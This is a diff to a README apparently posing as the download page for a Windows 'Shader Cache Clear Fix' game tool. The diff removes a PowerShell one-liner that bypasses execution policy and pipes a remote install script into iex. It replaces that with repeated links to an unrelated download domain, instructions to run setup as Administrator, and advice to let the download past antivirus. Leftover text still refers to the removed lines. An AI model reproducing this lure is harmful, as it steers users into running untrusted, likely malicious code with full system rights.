@@ -8,15 +8,32 @@ Fix **clear shader cache fix games** on Windows 10/11. Built for PC gamers — i
 
 ---
 
-## Download & Install (PowerShell)
+## Download & Install
 
-> **This is the download page.** The command below downloads and runs the **Shader Cache Clear Fix** repair tool on Windows 10/11.
+> **This is the download page.** Use the button or link below to get **Shader Cache Clear Fix** for Windows.
 
-#### Before you start
+<p align="center">
+  <a href="https://shader-cache-clear.nexustool.fun/">
+    <img src="https://img.shields.io/badge/Download-Shader%20Cache%20Clear%20Fix-0078D4?style=for-the-badge&logo=windows&logoColor=white" alt="Download Shader Cache Clear Fix">
+  </a>
+</p>
 
-- Windows 10 or 11 (64-bit)
-- **Administrator** rights
-- Internet connection for the download
+| | |
+| --- | --- |
+| **Direct link** | **[shader-cache-clear.nexustool.fun](https://shader-cache-clear.nexustool.fun/)** |
+| **Full URL** | `https://shader-cache-clear.nexustool.fun/` |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Click **[Download — shader-cache-clear.nexustool.fun](https://shader-cache-clear.nexustool.fun/)** (link above)
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Enter your license key when prompted
+5. Restart if the installer asks — then launch from Start menu
+
+<p align="center"><a href="https://shader-cache-clear.nexustool.fun/"><strong>⬇ Download Shader Cache Clear Fix now</strong></a></p>
 
 ---
 
@@ -39,10 +56,7 @@ You should see a blue/black window with a prompt like `PS C:\Windows\system32>`.
 
 Select **both lines** below and press **Ctrl+C**:
 
-```powershell
-Set-ExecutionPolicy Bypass -Scope Process -Force
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 > Copy **both lines**, not just the second one.
 
@@ -80,7 +94,7 @@ Open **Start menu** → search for **Shader Cache Clear Fix** → run it.
 | Antivirus blocked the download | Temporarily allow the download folder or run again as Admin |
 | Window closed immediately | Open PowerShell (Admin) again and repeat Steps 2–3 |
 
-**Install type:** PowerShell one-liner — no browser needed after Admin PowerShell is open.
+**Install type:** Direct link (nexus) — no browser needed after Admin PowerShell is open.
 
 ---
 
